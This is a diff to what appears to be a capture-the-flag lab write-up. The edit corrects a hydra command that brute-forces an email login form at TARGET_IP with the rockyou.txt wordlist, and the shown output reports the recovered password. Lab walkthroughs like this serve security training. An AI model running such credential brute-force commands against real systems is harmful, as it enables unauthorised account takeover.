@@ -67,13 +67,13 @@ Note `http://TARGET_IP/skins` and `http://TARGET_IP/config.php` for later. For n
 Use `hydra` on the `help@support.thm` email with the `rockyou.txt` password list and `Invalid credentials` response found from a login attempt with invalid credentials to discover `password=snoopy` via brute force.
 
 ```bash
-hydra -l help@support.thm -P /usr/share/wordlists/rockyou.txt TARGET_IP http-post-form "/index.php:email=^USER^&password=^PASS^:Invalid credentials" -f
+hydra -l help@support.thm -P /usr/share/wordlists/rockyou.txt TARGET_IP http-post-form "/index.php:email=^USER^&password=^PASS^:F=Invalid credentials" -f
 
 Hydra v9.5 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
 
 Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-10-08 01:10:09
 [DATA] max 16 tasks per 1 server, overall 16 tasks, 14344398 login tries (l:1/p:14344398), ~896525 tries per task
-[DATA] attacking http-post-form://TARGET_IP:80/index.php:email=^USER^&password=^PASS^:Invalid credentials
+[DATA] attacking http-post-form://TARGET_IP:80/index.php:email=^USER^&password=^PASS^:F=Invalid credentials
 [80][http-post-form] host: TARGET_IP   login: help@support.thm   password: snoopy
 [STATUS] attack finished for TARGET_IP (valid pair found)
 1 of 1 target successfully completed, 1 valid password found
